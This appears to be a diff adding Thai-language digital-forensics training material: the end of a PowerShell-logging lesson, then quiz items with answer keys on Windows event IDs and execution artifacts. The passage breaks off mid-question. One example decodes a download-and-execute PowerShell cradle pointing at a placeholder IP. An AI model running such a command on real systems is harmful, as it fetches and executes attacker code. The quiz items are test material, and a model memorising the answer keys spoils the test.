+      ถอด Base64 แบบ UTF-16LE ได้ `IEX (New-Object Net.WebClient).DownloadString('http://198.51.100.23/a.ps1')` คือ download cradle ที่โหลด script จาก `198.51.100.23` มารันใน memory parent เป็น Word ซึ่งปกติไม่สร้าง PowerShell รูปแบบนี้สอดคล้องกับเอกสารที่มี macro ขั้นต่อไป: หา 4104 ของเวลาเดียวกันเพื่อดูเนื้อหาของ `a.ps1` ที่ถูกรันจริง, หา Sysmon 3/22 ไปยัง IP นั้น และค้น parent-child คู่นี้ทั่วองค์กร
+
+      ## สมมติฐานและการตรวจสอบ
+
+      - "PowerShell นี้เป็นงาน admin ปกติ" เทียบกับ "เป็นการโจมตี": ดู parent process, ผู้ใช้, เวลา, ปลายทางเครือข่าย และเทียบกับ baseline ของ script ที่ทีม IT ใช้
+      - "payload รันใน memory เท่านั้น": 4104 คือหลักฐานที่ดีที่สุดเพราะเห็น code ที่ถูกรันจริงแม้ไม่มีไฟล์บนดิสก์
+      - "ผู้โจมตีหลบ logging": มองหา engine version 2, การหายไปของ 4104 ในช่วงที่ควรมี, หรือ 4104 ที่มีความพยายามแก้ AMSI
+      - **จุดบอด**: ถ้าไม่ได้เปิด script block logging จะเห็นเพียง 4104 ระดับ Warning บางส่วน; การไม่มี 4104 จึงไม่ได้แปลว่าไม่มี PowerShell; LOLBin ที่ถูกเปลี่ยนชื่อต้องดู `OriginalFileName` ใน Sysmon 1
+
+      ## ข้อผิดพลาดที่พบบ่อย
+
+      - ถอด Base64 เป็น UTF-8 แล้วได้ตัวอักษรคั่นด้วย null จึงคิดว่าถอดไม่ได้
+      - บล็อก `powershell.exe` ทั้งองค์กรทันทีทั้งที่ยังไม่รู้ scope และทำให้งาน IT หยุด
+      - ดูแค่ 4103 แล้วพลาดเนื้อหา script ที่อยู่ใน 4104
+      - เชื่อว่าไฟล์ signed ของ Microsoft ปลอดภัยเสมอ
+      - ไม่ประกอบ 4104 ที่แบ่งหลาย event ให้ครบตาม ScriptBlock ID
+
+      ## ในงานจริง
+
+      เปิด Script Block Logging, Module Logging และ Transcription ผ่าน Group Policy ส่ง log เข้า SIEM, ใช้ Sigma rule สำหรับ parent-child ที่ผิดปกติและ command line ของ LOLBins, ใช้ CyberChef ถอด payload และ Hayabusa/Chainsaw ค้น 4104 ใน `.evtx` ข้อคิด: *สำหรับ PowerShell, 4104 คือสิ่งที่ถูกรันจริง ส่วน command line คือสิ่งที่ถูกพิมพ์*
+
+questions:
+  # ---------------- windows-event-logs
+  - c: windows-event-logs
+    d: 1
+    f: concept-check
+    q: |
+      ใน Security Event ID 4624 ค่า `LogonType` ใดหมายถึงการ logon ผ่าน Remote Desktop (RDP)
+    a: 10 (RemoteInteractive)
+    x:
+      - 3 (Network)
+      - 2 (Interactive)
+      - 9 (NewCredentials)
+    why: |
+      Logon type 10 คือ RemoteInteractive ซึ่งเป็นการ logon ผ่าน Terminal Services/RDP ส่วน type 3 คือการเข้าถึงผ่านเครือข่าย เช่น SMB share หรือ `net use` ซึ่งมักถูกสับสนกับ RDP type 2 คือ logon ที่หน้าเครื่อง และ type 9 เกิดจาก `runas /netonly`
+
+  - c: windows-event-logs
+    d: 1
+    f: concept-check
+    q: |
+      Event ใดใน **System** log ที่บันทึกว่ามีการติดตั้ง service ใหม่ และมีให้เห็นโดยไม่ต้องเปิด audit policy เพิ่ม
+    a: 7045 จาก Service Control Manager
+    x:
+      - 4697 จาก Microsoft-Windows-Security-Auditing
+      - 4698 จาก Microsoft-Windows-Security-Auditing
+      - 104 จาก Microsoft-Windows-Eventlog
+    why: |
+      7045 อยู่ใน System log และ Service Control Manager เขียนเป็นค่าเริ่มต้น 4697 ก็บันทึกการติดตั้ง service เช่นกัน แต่อยู่ใน Security log และต้องเปิด Audit Security System Extension ก่อน 4698 คือการสร้าง scheduled task และ 104 คือการล้าง log
+
+  - c: windows-event-logs
+    d: 1
+    f: concept-check
+    q: |
+      ถ้าต้องการหาว่า process ใดบนเครื่อง resolve ชื่อโดเมนน่าสงสัย ควรค้น Sysmon Event ID ใด
+    a: Event ID 22 (DNSEvent)
+    x:
+      - Event ID 3 (NetworkConnect)
+      - Event ID 11 (FileCreate)
+      - Event ID 13 (RegistryEvent value set)
+    why: |
+      Sysmon 22 บันทึก DNS query พร้อม `QueryName`, `QueryResults` และ `Image` ของ process ที่ถาม Sysmon 3 บันทึกการเชื่อมต่อเครือข่ายด้วย IP และ port ซึ่งอาจไม่มีชื่อโดเมนที่ process ขอ ส่วน 11 และ 13 เป็นเรื่องไฟล์และ registry
+
+  - c: windows-event-logs
+    d: 1
+    f: concept-check
+    q: |
+      Security Event ID 4672 ที่เกิดทันทีหลัง 4624 และมี Logon ID เดียวกัน บอกอะไรเกี่ยวกับ logon นั้น
+    a: logon นั้นได้รับสิทธิ์พิเศษระดับ admin เช่น SeDebugPrivilege
+    x:
+      - logon นั้นใช้ explicit credentials ที่ต่างจากบัญชีที่ logon อยู่เดิม
+      - บัญชีนั้นเพิ่งถูกเพิ่มเข้า local group Administrators ของเครื่อง
+      - logon นั้นล้มเหลวเพราะบัญชีไม่มีสิทธิ์เพียงพอ
+    why: |
+      4672 (Special privileges assigned to new logon) บอกว่า session ใหม่ได้สิทธิ์อ่อนไหวที่บัญชีระดับ admin ได้ จึงใช้แยก logon ของบัญชีสิทธิ์สูง การใช้ explicit credentials คือ 4648 และการเพิ่มสมาชิกเข้า local group คือ 4732 ซึ่งเป็นเหตุการณ์คนละอย่าง
+
+  - c: windows-event-logs
+    d: 2
+    f: artifact-analysis
+    q: |
+      Security log ของเซิร์ฟเวอร์ `APP02` มี event ลักษณะนี้หลายร้อยรายการภายใน 10 นาที ทุกรายการมาจาก IP เดียวกันแต่ `TargetUserName` ไม่ซ้ำกันเลย และไม่มี 4624 จาก IP นี้
+
+      ```text
+      EventID: 4625  LogonType: 3  TargetUserName: m.sombat  IpAddress: 10.20.9.44
+      Status: 0xC000006D  SubStatus: 0xC0000064  AuthenticationPackageName: NTLM
+      ```
+
+      ข้อใดตีความถูกต้องที่สุด
+    a: มีการไล่ลองชื่อผู้ใช้ที่ไม่มีอยู่จริง และยังไม่พบ logon สำเร็จ
+    x:
+      - ชื่อผู้ใช้ถูกต้องแต่รหัสผ่านผิด แสดงว่าผู้โจมตีรู้รายชื่อพนักงานทั้งหมดแล้ว
+      - บัญชีเหล่านี้ถูก lock out แล้ว ผู้ใช้จริงจะ logon ไม่ได้จนกว่าจะปลดล็อก
+      - การ brute force สำเร็จแล้ว เพราะ 4625 ปริมาณมากมักจบด้วยการเข้าถึง
+    why: |
+      SubStatus `0xC0000064` หมายถึงไม่มีชื่อผู้ใช้นี้ในระบบ ชื่อที่ไม่ซ้ำกันจาก IP เดียวจึงเข้ากับการเดาหรือไล่ชื่อผู้ใช้ และเมื่อไม่มี 4624 จาก IP นี้ก็ไม่มีหลักฐานว่าเข้าได้ รหัสผ่านผิดจะเป็น `0xC000006A` และบัญชีถูก lock จะเป็น `0xC0000234` การสรุปว่าสำเร็จต้องมี 4624 รองรับ
+
+  - c: windows-event-logs
+    d: 2
+    f: hypothesis-reasoning
+    q: |
+      สมมติฐาน: "ผู้โจมตีที่ยึดเครื่อง `WS-ENG21` ได้ ใช้รหัสผ่านของ `adm_wichai` สั่ง `net use \\FS01\c$ /user:CORP\adm_wichai` เพื่อเข้า `FS01`" หลักฐานใดบน **`WS-ENG21`** ที่ตรงกับสมมติฐานนี้โดยตรงที่สุด
+    a: Event 4648 ระบุ `adm_wichai` และ `TargetServerName` เป็น `FS01`
+    x:
+      - Event 4624 LogonType 2 ของบัญชี `adm_wichai` บน `WS-ENG21`
+      - Event 7045 บน `WS-ENG21` ที่ติดตั้ง service ชื่อแปลกในเวลาเดียวกัน
+      - Event 4672 บน domain controller สำหรับบัญชี `adm_wichai`
+    why: |
+      4648 (logon using explicit credentials) ถูกเขียนบนเครื่องต้นทางเมื่อ process ใช้ credential ที่ระบุเองไปยังเครื่องอื่น พร้อมชื่อเซิร์ฟเวอร์ปลายทาง จึงตรงกับการใช้ `net use /user:` ส่วน 4624 type 2 บอกการ logon ที่หน้าเครื่อง ซึ่งไม่ได้เกิดในสมมติฐานนี้ ฝั่ง `FS01` จะเห็น 4624 type 3 ไม่ใช่บน `WS-ENG21`
+
+  - c: windows-event-logs
+    d: 2
+    f: artifact-analysis
+    q: |
+      Security log ของเครื่อง `WS-FIN02` (เวลา UTC):
+
+      ```text
+      2026-11-05 22:41:03  4720  SubjectUserName: helpdesk01  TargetUserName: support$
+      2026-11-05 22:41:05  4732  SubjectUserName: helpdesk01  MemberSid: S-1-5-21-3623811015-3361044348-30300820-1013
+                                 TargetUserName: Administrators  TargetDomainName: Builtin
+      ```
+
+      SID `...-1013` เป็นของ `support$` ข้อใดสรุปได้ถูกต้อง
+    a: session ของ `helpdesk01` สร้างบัญชี local ใหม่ แล้วเพิ่มเข้ากลุ่ม Administrators
+    x:
+      - บัญชี `support$` สร้างบัญชี `helpdesk01` แล้วให้สิทธิ์ admin กับตัวเอง
+      - เครื่อง `support$` ถูก join เข้าโดเมน ซึ่งเป็นงานปกติของทีม helpdesk
+      - "`helpdesk01` logon เข้า `WS-FIN02` ด้วยสิทธิ์ admin สำเร็จสองครั้ง"
+    why: |
+      ใน 4720 และ 4732 `SubjectUserName` คือผู้กระทำ ส่วน `TargetUserName` ของ 4720 คือบัญชีที่ถูกสร้าง และของ 4732 คือกลุ่มที่ถูกแก้ ชื่อที่ลงท้ายด้วย `$` เลียนแบบ computer account แต่ 4720 คือการสร้าง user account บนเครื่อง ไม่ใช่การ join โดเมน รูปแบบนี้คือ persistence ด้วยบัญชี admin ใหม่ที่ต้องถามต่อว่าใครควบคุม `helpdesk01` อยู่
+
+  - c: windows-event-logs
+    d: 2
+    f: scenario-decision
+    q: |
+      ระหว่างสืบสวนเซิร์ฟเวอร์ `DB03` นักวิเคราะห์ค้น Security log ไม่พบ Event 4688 แม้แต่รายการเดียวในช่วงเกิดเหตุ และกำลังจะเขียนว่า "ไม่มี process แปลกปลอมถูกรันบน DB03" สิ่งที่ควรทำก่อนเขียนข้อสรุปนี้คืออะไร
+    a: ตรวจว่าเปิด Audit Process Creation หรือไม่ และ log ครอบคลุมช่วงเหตุหรือไม่
+    x:
+      - เขียนข้อสรุปได้เลย เพราะ Windows บันทึก 4688 ทุกครั้งที่มีการสร้าง process
+      - ล้าง Security log แล้วเปิด audit ใหม่ เพื่อให้ได้ข้อมูลสะอาดสำหรับการเฝ้าดูต่อ
+      - ค้น 4624 แทน เพราะ process ทุกตัวต้องมี logon ใหม่ของตัวเองเสมอ
+    why: |
+      4688 จะมีก็ต่อเมื่อเปิด Audit Process Creation ไว้ (ไม่ได้เปิดเป็นค่าเริ่มต้น) และ log อาจถูกเขียนทับไปแล้ว ความไม่มี event จึงพิสูจน์อะไรไม่ได้จนกว่าจะยืนยัน coverage การล้าง log คือการทำลายหลักฐาน และ 4624 ไม่ได้เกิดต่อ process
+
+  - c: windows-event-logs
+    d: 2
+    f: hypothesis-reasoning
+    q: |
+      บน domain controller พบ Security Event 1102 เวลา 03:12 ระบุ `SubjectUserName: adm_t.k` ไม่มี change ticket และ SIEM ยังมีสำเนา event ก่อนหน้าที่ถูก forward ไว้ สมมติฐานใดได้รับการสนับสนุนดีที่สุด
+    a: ผู้ที่ใช้บัญชี `adm_t.k` สั่งล้าง Security log โดยตั้งใจ
+    x:
+      - log เต็มแล้ว Windows วนเขียนทับรายการเก่าเองตามขนาดที่ตั้งไว้
+      - Windows Update ล้าง log ระหว่างติดตั้ง patch ตอนกลางคืน
+      - การส่ง log ไป SIEM ทำให้ Windows ลบ log ฝั่งเครื่องอัตโนมัติ
+    why: |
+      1102 (The audit log was cleared) เกิดเมื่อมีผู้ล้าง Security log และบันทึกบัญชีที่ทำ การวนเขียนทับตามขนาดไม่ได้สร้าง 1102 จึงไม่ใช่คำอธิบาย ขั้นต่อไปคือดู logon ของ `adm_t.k` ช่วงนั้นจากสำเนาใน SIEM และถามว่าใครควบคุมบัญชีนี้
+
+  - c: windows-event-logs
+    d: 3
+    f: artifact-analysis
+    q: |
+      เหตุการณ์สองรายการบนเครื่อง `FS01`:
+
+      ```text
+      Security 4624  2026-11-02 01:30:58  LogonType: 3  TargetUserName: svc_backup
+                     IpAddress: 10.20.5.37  TargetLogonId: 0x8A1C2F
+      Sysmon 1       UtcTime: 2026-11-02 01:31:04.218
+                     Image: C:\Windows\Temp\rcx41.tmp.exe
+                     ParentImage: C:\Windows\System32\cmd.exe
+                     User: CORP\svc_backup  LogonId: 0x8A1C2F  IntegrityLevel: High
+      ```
+
+      ข้อใดเป็นข้อสรุปและก้าวต่อไปที่เหมาะสมที่สุด
+    a: process นี้รันใน session ของ network logon จาก 10.20.5.37 จึงควร pivot ไปดูเครื่องนั้นต่อ
+    x:
+      - process นี้รันโดยผู้ใช้ที่นั่งหน้าเครื่อง FS01 เพราะมี parent เป็น cmd.exe จึงควรสัมภาษณ์ผู้ใช้
+      - logon type 3 รัน process ไม่ได้ สองเหตุการณ์จึงไม่เกี่ยวกัน ควรหาต้นเหตุจาก RDP log แทน
+      - process นี้รันผ่าน RDP เพราะ IntegrityLevel เป็น High จึงควรดู 4624 type 10 ต่อ
+    why: |
+      `LogonId` ใน Sysmon 1 ตรงกับ `TargetLogonId` ของ 4624 จึงผูก process เข้ากับ network logon จาก `10.20.5.37` ได้ การรันคำสั่งระยะไกลแบบ PsExec หรือ WMI ทำให้ process เกิดภายใต้ logon type 3 ได้ IntegrityLevel High บอกระดับสิทธิ์ ไม่ได้บอกช่องทางการ logon ต้นทางจึงเป็น pivot ที่ควรตามต่อ
+
+  - c: windows-event-logs
+    d: 3
+    f: hypothesis-reasoning
+    q: |
+      เซิร์ฟเวอร์ `ERP01` มี 4624 LogonType 10 ของบัญชี `somchai` เวลา 23:40 จาก `IpAddress: 10.20.200.14` ซึ่งอยู่ใน VPN address pool มีสองสมมติฐาน: H1 สมชายทำงานดึกเอง, H2 ผู้โจมตีใช้รหัสผ่านที่ขโมยมาผ่าน VPN หลักฐานใด **แยก** สองสมมติฐานนี้ได้ดีที่สุด
+    a: VPN log ที่บอกว่า 10.20.200.14 ถูกแจกให้ session ใด จาก public IP และอุปกรณ์ใด
+    x:
+      - Event 4672 ที่ตามหลัง 4624 นี้ และแสดงว่าบัญชีได้รับ special privileges ระดับ admin
+      - Event 4634 ที่บอกว่า session นี้สิ้นสุดเมื่อใดและใช้เวลานานเท่าใดบนเซิร์ฟเวอร์
+      - การยืนยันว่า 4624 นี้เป็น LogonType 10 จริง ไม่ใช่ LogonType 3 ที่มาจาก SMB
+    why: |
+      หลักฐานที่ diagnostic คือหลักฐานที่เข้ากับสมมติฐานหนึ่งแต่ไม่เข้ากับอีกสมมติฐาน VPN log ผูก IP ภายในกับ public IP และอุปกรณ์ จึงบอกได้ว่าเป็นอุปกรณ์ของสมชายหรือไม่ ส่วน 4672, 4634 และชนิดของ logon เกิดได้เหมือนกันทั้งสองกรณี จึงไม่ช่วยแยก
+
+  - c: windows-event-logs
+    d: 3
+    f: prioritization
+    q: |
+      บริษัท สยามโลจิสติกส์ จำกัด เพิ่งพบการบุกรุก ข้อเท็จจริง: Security log ของ domain controller วนเขียนทับทุกราว 6 ชั่วโมงและไม่ได้ส่งเข้า SIEM; Sysmon log ของ workstation ถูก forward เข้า SIEM แล้ว; System log ของเซิร์ฟเวอร์ไฟล์ย้อนไปได้หลายเดือน งานใดควรทำก่อน
+    a: export Security log ของ domain controller ทันที แล้วจึงเก็บแหล่งอื่น
+    x:
+      - ดึง Sysmon log ของทุก workstation จาก SIEM มาวิเคราะห์ให้ครบก่อน
+      - เก็บ System log ของเซิร์ฟเวอร์ไฟล์ก่อน เพราะมีข้อมูลย้อนหลังมากที่สุด
+      - เพิ่มขนาด Security log ของ domain controller แล้วรอเก็บหลังจบการ triage
+    why: |
+      ลำดับการเก็บควรเริ่มจากหลักฐานที่หายเร็วที่สุดและไม่มีสำเนาที่อื่น Security log ของ DC วนทับในไม่กี่ชั่วโมงและไม่มีใน SIEM จึงต้อง export ก่อน การเพิ่มขนาด log ช่วยเฉพาะข้อมูลในอนาคต ส่วนรายการที่ถูกทับไปก่อนจะกลับมาไม่ได้ Sysmon log ใน SIEM และ System log ที่ย้อนได้หลายเดือนรอได้
+
+  # ---------------- execution-artifacts
+  - c: execution-artifacts
+    d: 1
+    f: concept-check
+    q: |
+      Artifact ใดเก็บ SHA1 hash ของไฟล์ executable ไว้ ทำให้นำไป pivot ค้นไฟล์เดียวกันทั่วองค์กรได้
+    a: Amcache.hve
+    x:
+      - Prefetch (.pf)
+      - UserAssist
+      - BAM
+    why: |
+      Amcache (`InventoryApplicationFile`) เก็บ path, ข้อมูล publisher และ SHA1 ของไฟล์ จึงใช้ค้นไฟล์เดียวกันข้ามเครื่องได้ Prefetch เก็บชื่อ exe, run count, เวลารัน และไฟล์ที่ถูกโหลด แต่ไม่มี hash ของไฟล์ UserAssist และ BAM เก็บ path และเวลา
+
+  - c: execution-artifacts
+    d: 1
+    f: concept-check
+    q: |
+      ชื่อ value ใต้ key `UserAssist\{GUID}\Count` ใน `NTUSER.DAT` ถูกเข้ารหัสแบบใด
+    a: ROT13
+    x:
+      - Base64
+      - UTF-16LE แบบ hex
+      - XOR ด้วย key คงที่
+    why: |
+      UserAssist เก็บชื่อโปรแกรมเป็น ROT13 ซึ่งเป็นแค่การเลื่อนตัวอักษร ไม่ใช่การเข้ารหัสที่ปลอดภัย เครื่องมืออย่าง Registry Explorer หรือ RECmd ถอดให้อัตโนมัติ Base64 เป็นรูปแบบของ `-EncodedCommand` ใน PowerShell ไม่ใช่ UserAssist
+
+  - c: execution-artifacts
+    d: 1
+    f: concept-check
+    q: |
+      นักวิเคราะห์ไม่พบไฟล์ใดเลยใน `C:\Windows\Prefetch\` บน Windows Server 2022 ที่ไม่เคยถูกปรับค่า สาเหตุที่เป็นไปได้มากที่สุดคืออะไร
+    a: Prefetch ถูกปิดเป็นค่าเริ่มต้นบน Windows Server
+    x:
+      - Windows Server ย้ายข้อมูล Prefetch ไปเก็บใน Amcache.hve
+      - Prefetch ถูกล้างทุกครั้งที่ reboot บนระบบ Server
+      - Prefetch บันทึกเฉพาะโปรแกรมที่ผู้ใช้ทั่วไปรัน
+    why: |
+      Windows Server ปิด Prefetch ไว้เป็นค่าเริ่มต้น โฟลเดอร์ว่างจึงเป็นเรื่องปกติและไม่ใช่หลักฐานว่าไม่มีการรัน หรือว่ามีผู้ลบ บน Server ต้องพึ่ง 4688, Sysmon 1 หรือ EDR แทน Amcache เป็น artifact คนละชนิดและไม่ได้แทนที่ Prefetch
+
+  - c: execution-artifacts
+    d: 1
+    f: concept-check
+    q: |
+      ไฟล์ LNK ใน `%APPDATA%\Microsoft\Windows\Recent\` ที่ชี้ไปยัง `\\FS01\HR\salary_2026.xlsx` พิสูจน์อะไรได้
+    a: ผู้ใช้เจ้าของ profile เคยเปิดไฟล์นั้นผ่าน shell
+    x:
+      - ไฟล์นั้นถูก copy มาเก็บบนเครื่องของผู้ใช้
+      - macro ในไฟล์นั้นถูกรันบนเครื่องของผู้ใช้
+      - ไฟล์นั้นถูกส่งออกนอกองค์กรทาง email
+    why: |
+      LNK ใน Recent ถูกสร้างเมื่อผู้ใช้เปิดไฟล์หรือโฟลเดอร์ และเก็บ path, MAC times ของ target และข้อมูล volume จึงพิสูจน์ว่าผู้ใช้เข้าถึงไฟล์นั้น มันไม่ได้พิสูจน์ว่ามีการ copy, การรัน macro หรือการส่งออก ซึ่งต้องใช้หลักฐานชนิดอื่น
+
+  - c: execution-artifacts
+    d: 2
+    f: artifact-analysis
+    q: |
+      ผลจาก AppCompatCacheParser บนเครื่อง Windows 10:
+
+      ```text
+      CacheEntryPosition: 14
+      Path: C:\Users\Public\svch0st.exe
+      LastModifiedTimeUTC: 2026-10-28 07:15:42
+      ```
+
+      ร่างรายงานเขียนว่า "svch0st.exe ถูกรันเมื่อ 2026-10-28 07:15:42 UTC" ข้อใดแก้ไขได้ถูกต้องที่สุด
+    a: รายการนี้บอกว่าไฟล์เคยอยู่ที่ path นี้ และเวลาคือ last modified ของไฟล์ ไม่ใช่เวลารัน
+    x:
+      - ถูกต้อง เพราะ Shimcache เพิ่มรายการเฉพาะไฟล์ที่ถูกรันจริง และบันทึกเวลาที่รันไว้ด้วย
+      - ถูกต้องเรื่องการรัน แต่เวลาที่แท้จริงคือเวลาที่เครื่อง shutdown ครั้งถัดไปหลังจากนั้น
+      - รายการนี้ใช้ไม่ได้เลย เพราะ Shimcache บันทึกเฉพาะไฟล์ที่ sign โดย Microsoft เท่านั้น
+    why: |
+      บน Windows 10/11 Shimcache เป็นหลักฐานว่าไฟล์มีอยู่ ไม่ใช่หลักฐานการรันโดยลำพัง และเวลาที่เก็บคือ last modified time ของไฟล์ การเขียน shutdown ลง registry เป็นเรื่องของเวลาที่ข้อมูลถูกบันทึก ไม่ใช่เวลารัน ถ้าต้องการยืนยันการรันให้หา Prefetch, BAM, Sysmon 1 หรือ 4688
+
+  - c: execution-artifacts
+    d: 2
+    f: hypothesis-reasoning
+    q: |
+      สมมติฐาน: "ผู้ใช้ `nattaya` ดับเบิลคลิกเปิด `invoice_viewer.exe` เองจาก Explorer" (ไม่ใช่ถูกรันโดย service หรือ scheduled task) หลักฐานใดสนับสนุนสมมติฐานนี้ได้ตรงที่สุด
+    a: รายการ `invoice_viewer.exe` ใน UserAssist ของผู้ใช้ nattaya
+    x:
+      - Prefetch file ของ `INVOICE_VIEWER.EXE` ที่มี run count เท่ากับ 1
+      - รายการ `invoice_viewer.exe` ใน Amcache.hve พร้อม SHA1 ของไฟล์
+      - รายการ `invoice_viewer.exe` ใน Shimcache ของ SYSTEM hive
+    why: |
+      UserAssist อยู่ใน hive ของผู้ใช้แต่ละคนและบันทึกโปรแกรม GUI ที่เปิดผ่าน Explorer จึงผูกการรันกับผู้ใช้และการกระทำของผู้ใช้ Prefetch พิสูจน์การรันได้แต่ไม่บอกว่าใครหรือรันอย่างไร ส่วน Amcache และ Shimcache เป็นข้อมูลระดับเครื่องที่บอกแค่ว่าไฟล์มีอยู่
+
+  - c: execution-artifacts
+    d: 2
+    f: artifact-analysis
+    q: |
+      ใน `C:\Windows\Prefetch\` ของ workstation พบสองไฟล์นี้:
+
+      ```text
+      CHROMEUPDATE.EXE-1B7E0F2A.pf   RunCount: 1
+      CHROMEUPDATE.EXE-6C44D9B3.pf   RunCount: 5
+      ```
+
+      ข้อใดอธิบายได้ถูกต้องที่สุด
+    a: exe ชื่อเดียวกันถูกรันจากสอง path ที่ต่างกันบนเครื่อง
+    x:
+      - exe ตัวเดียวกันรันจาก path เดิม แต่ด้วยผู้ใช้สองคน
+      - ไฟล์หนึ่งเป็นสำเนาสำรองที่ Windows สร้างเมื่อ Prefetch เต็ม
+      - exe ถูกอัปเดตเวอร์ชันใหม่ hash ของ Prefetch จึงเปลี่ยน
+    why: |
+      ค่า hash ในชื่อไฟล์ Prefetch คำนวณจาก path ของ executable (และสำหรับ host process บางตัวรวม command line ด้วย) ชื่อเดียวกันแต่ hash ต่างกันจึงหมายถึงรันจากตำแหน่งต่างกัน ซึ่งควรสงสัยเมื่อชื่อเลียนแบบซอฟต์แวร์จริง Prefetch ไม่แยกตามผู้ใช้ และการเปลี่ยนเนื้อไฟล์ที่ path เดิมไม่ได้เปลี่ยน hash นี้
+
+  - c: execution-artifacts
+    d: 2
+    f: scenario-decision
+    q: |
+      ต้องตอบว่า `adfind.exe` ถูกรันบนเซิร์ฟเวอร์ `APP05` (Windows Server 2019, ตั้งค่าเริ่มต้น) หรือไม่ พบรายการใน Amcache แต่ไม่พบ Prefetch องค์กรมี Sysmon และส่งเข้า SIEM ขั้นต่อไปที่ดีที่สุดคืออะไร
+    a: ค้น Sysmon Event 1 ของ `adfind.exe` บน `APP05` ใน SIEM และใช้ Amcache เป็นหลักฐานว่าไฟล์มีอยู่
+    x:
+      - สรุปว่าไม่ถูกรัน เพราะบน Windows ทุกรุ่นและทุก edition การรันโปรแกรมจะสร้าง Prefetch เสมอ
+      - สรุปว่าถูกรันแล้ว เพราะ Amcache บันทึกเฉพาะโปรแกรมที่ถูกรันจริงบนเครื่องนั้นเท่านั้น
+      - เปิด Prefetch บน APP05 ตอนนี้ แล้วกลับมาตรวจโฟลเดอร์ Prefetch อีกครั้งในวันพรุ่งนี้
+    why: |
+      Prefetch ปิดเป็นค่าเริ่มต้นบน Windows Server ความไม่มีไฟล์ `.pf` จึงไม่บอกอะไร ส่วน Amcache บอกการมีอยู่และอาจมีไฟล์ที่ไม่เคยรัน Sysmon 1 คือหลักฐานการรันโดยตรงพร้อม command line และ parent การเปิด Prefetch ตอนนี้ไม่ย้อนบันทึกการรันในอดีต
+
+  - c: execution-artifacts
+    d: 2
+    f: hypothesis-reasoning
+    q: |
+      สมมติฐาน: "บัญชี `S-1-5-21-...-1107` ใช้ `rclone.exe` ส่งข้อมูลจำนวนมากออกจาก `WS-FIN07` ในคืนวันที่ 3 พฤศจิกายน" artifact ใดบนเครื่องช่วยทดสอบ **ปริมาณข้อมูลที่ส่งออกต่อแอปต่อผู้ใช้** ได้ดีที่สุด
+    a: SRUM (`SRUDB.dat`)
+    x:
+      - Prefetch ของ `RCLONE.EXE`
+      - BAM ของ SID นั้น
+      - Jump lists ของผู้ใช้นั้น
+    why: |
+      SRUM บันทึกการใช้ทรัพยากรต่อแอปต่อผู้ใช้เป็นช่วงเวลา รวมถึงจำนวน byte ที่ส่งและรับ จึงทดสอบส่วน "ปริมาณมาก" ของสมมติฐานได้ Prefetch และ BAM ยืนยันการรันและเวลา แต่ไม่มีปริมาณข้อมูล ส่วน jump lists บอกไฟล์ที่ผู้ใช้เปิดผ่านแอป
+
+  - c: execution-artifacts
+    d: 3
+    f: hypothesis-reasoning
+    q: |
+      บนเครื่อง `WS-ENG21` (Windows 11) พบ:
+
+      - Amcache มี `c:\users\public\nc64.exe` พร้อม SHA1
+      - ไม่มีไฟล์ `NC64.EXE-*.pf` ขณะที่ Prefetch ของโปรแกรมอื่นถูกอัปเดตในวันเดียวกัน
+
+      มีสองสมมติฐาน: H1 nc64.exe ถูกรันแล้วไฟล์ Prefetch ถูกลบ, H2 nc64.exe ถูกวางไว้แต่ไม่เคยรัน หลักฐานใด **แยก** สองสมมติฐานได้ดีที่สุด
+    a: รายการ `FILE_DELETE` ของ `NC64.EXE-*.pf` ใน `$UsnJrnl`
+    x:
+      - SHA1 ใน Amcache ที่ตรงกับ netcat เวอร์ชันที่รู้จักใน VirusTotal
+      - รายการ `nc64.exe` ใน Shimcache ของ SYSTEM hive บนเครื่องเดียวกัน
+      - เวลา `$SI` Created ของไฟล์ `nc64.exe` ใน `$MFT` ของ volume C
+    why: |
+      ถ้า H1 จริง USN journal ควรมีการสร้างและลบไฟล์ `.pf` ของ nc64 ถ้า H2 จริงจะไม่มี จึงเป็นหลักฐานที่ diagnostic SHA1 บอกว่าไฟล์คืออะไร และ Shimcache กับเวลาสร้างไฟล์บอกว่าไฟล์มีอยู่และมาเมื่อใด ซึ่งเข้ากับทั้งสองสมมติฐาน จึงไม่ช่วยแยก
+
+  - c: execution-artifacts
+    d: 3
+    f: artifact-analysis
+    q: |
+      ข้อมูลจาก `WS-FIN07`:
+
+      ```text
+      SYSTEM\CurrentControlSet\Services\bam\State\UserSettings\S-1-5-21-2141183054-2399327185-3109411829-1107
+        \Device\HarddiskVolume3\Users\Public\rclone.exe   2026-11-03 19:42:15 UTC
+
+      PECmd: RCLONE.EXE-8F2A11C4.pf  RunCount: 3
+             LastRun: 2026-11-03 19:42:11  Other run times: 19:10:05, 18:55:40
+      ```
+
+      ข้อใดสรุปได้จากข้อมูลทั้งสองแหล่งรวมกัน
+    a: rclone.exe ถูกรันหลายครั้งในเย็นวันนั้น ครั้งล่าสุดราว 19:42 ภายใต้ผู้ใช้ SID ลงท้าย 1107
+    x:
+      - rclone.exe ถูกดาวน์โหลดโดยผู้ใช้ SID 1107 เมื่อ 19:42 แล้วถูกรันโดยบัญชี SYSTEM อีกสามครั้ง
+      - rclone.exe ส่งข้อมูลออกสามครั้ง ครั้งละหนึ่งชุด ไปยัง cloud storage ที่ผู้โจมตีควบคุมอยู่
+      - rclone.exe ถูกรันครั้งเดียวเมื่อ 19:42 ส่วนเวลาอื่นเป็นแค่การเปิดดูไฟล์ผ่าน Explorer
+    why: |
+      Prefetch ให้ run count และเวลารันล่าสุดหลายครั้ง ส่วน BAM อยู่ใต้ SID ของผู้ใช้จึงผูกการรันกับบัญชีนั้น และเวลาทั้งสองแหล่งสอดคล้องกัน ไม่มี artifact ใดบอกว่าไฟล์มาอย่างไรหรือส่งข้อมูลไปที่ใด ข้อสรุปเรื่องปลายทางต้องใช้ config ของ rclone และ network evidence
+
+  - c: execution-artifacts
+    d: 3
+    f: prioritization
+    q: |
+      เครื่อง Windows 10 ที่ติด malware ยังเปิดอยู่และไม่ได้ reboot มาหลายวัน ทีม IT เสนอให้ดึงปลั๊กทันทีเพื่อหยุด malware ทีม IR ต้องการรักษาหลักฐานการมีอยู่ของไฟล์ล่าสุดจาก Shimcache ด้วย ลำดับใดเหมาะสมที่สุด
+    a: เก็บ memory ก่อน แล้วจึงตัดเครือข่ายหรือปิดเครื่อง เพราะ Shimcache ล่าสุดยังอยู่ใน memory
+    x:
+      - ดึงปลั๊กก่อน แล้วอ่าน Shimcache จาก SYSTEM hive ใน disk image ซึ่งจะมีรายการครบทุกรายการ
+      - export SYSTEM hive ด้วย `reg save` ก่อน เพราะรายการล่าสุดถูกเขียนลง hive บนดิสก์ไว้แล้ว
